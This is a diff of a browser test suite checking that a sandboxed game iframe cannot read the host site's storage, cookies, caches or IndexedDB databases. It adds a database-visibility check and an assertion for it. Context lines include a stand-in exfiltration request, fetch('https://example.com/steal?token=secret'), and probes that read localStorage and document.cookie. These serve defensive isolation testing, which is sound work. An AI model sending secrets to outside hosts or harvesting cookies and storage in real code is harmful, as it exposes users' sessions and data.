@@ -686,10 +686,12 @@ try {
       report.seesSiteStorage = Object.keys(window.localStorage).filter((k) => k !== 'pwn').join() + document.cookie;
       // ...and the browser's real storage stays closed to it.
       try {
-        window.indexedDB.open('pwn');
+        await window.caches.keys();
       } catch (e) {
         report.realStorageBlocked = e.name === 'SecurityError';
       }
+      // The same for databases: a stand-in of the game's own, where the site's are not to be seen
+      report.seesDatabases = (await window.indexedDB.databases()).map((d) => d.name).join();
 
       try {
         await fetch('https://example.com/steal?token=secret');
@@ -743,6 +745,7 @@ try {
     assert.strictEqual(frameAttrs.report.origin, 'null');
     assert.strictEqual(frameAttrs.report.parentDocumentBlocked, true);
     assert.strictEqual(frameAttrs.report.realStorageBlocked, true);
+    assert.strictEqual(frameAttrs.report.seesDatabases, '', 'the frame sees no database of the site');
     assert.strictEqual(frameAttrs.report.seesSiteStorage, '', 'the frame reads nothing the site stored');
     assert.strictEqual(frameAttrs.siteHasPwn, null, 'what the game stores never lands in the site\'s own localStorage');
     assert.strictEqual(frameAttrs.siteHasOwn, true);
